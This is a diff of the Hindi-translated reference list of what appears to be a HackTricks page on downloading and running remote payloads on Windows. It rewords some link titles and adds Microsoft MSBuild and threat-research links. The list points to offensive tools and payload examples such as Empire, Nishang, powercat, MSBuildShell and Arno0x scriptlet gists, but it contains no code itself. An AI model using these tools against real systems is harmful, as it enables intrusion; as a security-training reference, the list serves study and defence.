-- [5] [रिमोट पेलोड डाउनलोड करने और मनमाना कोड निष्पादित करने के लिए Windows वनलाइनर](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
-- [6] [Check Point Research – Pure Curtain के पीछे: RAT से Builder और फिर Coder तक](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
-- [7] [calc.hta – HTA रिवर्स एक्ज़ीक्यूशन उदाहरण (Arno0x gist)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
-- [8] [scriptlet.sct – mshta/rundll32 scriptlet उदाहरण (Arno0x gist)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
-- [9] [regsvr32.sct – Regsvr32 scriptlet उदाहरण (Arno0x gist)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
-- [10] [wmic.xsl – WMIC XSL स्टाइलशीट उदाहरण (Arno0x gist)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
+- [5] [रिमोट पेलोड डाउनलोड करने और मनमाना कोड चलाने के लिए Windows One-liners](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
+- [6] [Check Point Research – शुद्ध पर्दे के पीछे: RAT से बिल्डर और फिर कोडर तक](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [7] [calc.hta – HTA रिवर्स एक्ज़ीक्यूशन का उदाहरण (Arno0x gist)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
+- [8] [scriptlet.sct – mshta/rundll32 scriptlet का उदाहरण (Arno0x gist)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
+- [9] [regsvr32.sct – Regsvr32 scriptlet का उदाहरण (Arno0x gist)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
+- [10] [wmic.xsl – WMIC XSL स्टाइलशीट का उदाहरण (Arno0x gist)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
 - [11] [एक्सेस टोकन – Win32 ऐप्स (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-tokens)
 - [12] [Windows के लिए Sudo (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/advanced-settings/sudo/)
 - [13] [LOLBAS](https://lolbas-project.github.io/)
 - [14] [GTFOBins](https://gtfobins.github.io/)
 - [15] [sbd | Kali Linux टूल्स](https://www.kali.org/tools/sbd/)
 - [16] [MSBuildShell](https://github.com/Cn33liz/MSBuildShell)
-- [17] [कंपाइलर विकल्प – भाषा सुविधा नियम (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/language)
+- [17] [कंपाइलर विकल्प – भाषा सुविधा के नियम (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/language)
 - [18] [कंपाइलर विकल्प – आउटपुट विकल्प (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/output)
 - [19] [Nishang](https://github.com/samratashok/nishang)
 - [20] [Invoke-WebRequest (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/Microsoft.PowerShell.Utility/Invoke-WebRequest?view=powershell-5.1)
 - [21] [Invoke-Expression (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/invoke-expression?view=powershell-7.5)
 - [22] [powercat](https://github.com/besimorhino/powercat)
-- [23] [Empire (संग्रहीत रिपॉज़िटरी)](https://github.com/EmpireProject/Empire)
+- [23] [Empire (संग्रहित रिपॉज़िटरी)](https://github.com/EmpireProject/Empire)
 - [24] [Unicorn](https://github.com/trustedsec/unicorn)
 - [25] [WinPwn](https://github.com/SecureThisShit/WinPwn)
 - [26] [Empire Wiki](https://bc-security.gitbook.io/empire-wiki/)
-- [27] [multi_generate_agent | Empire Wiki](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
-- [28] [Unit 42 - Blinder Tunnel अभियान ने इराकी इन्फ्रास्ट्रक्चर को निशाना बनाया](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [27] [multi_generate_agent | एम्पायर विकि](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
+- [28] [Unit 42 - Blinder Tunnel अभियान ने इराकी बुनियादी ढाँचे को निशाना बनाया](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [29] [Microsoft Learn - UsingTask तत्व (MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn - MSBuild के लिए टास्क लिखें](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs - PavinLoader की नई श्रृंखला के अंदर](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
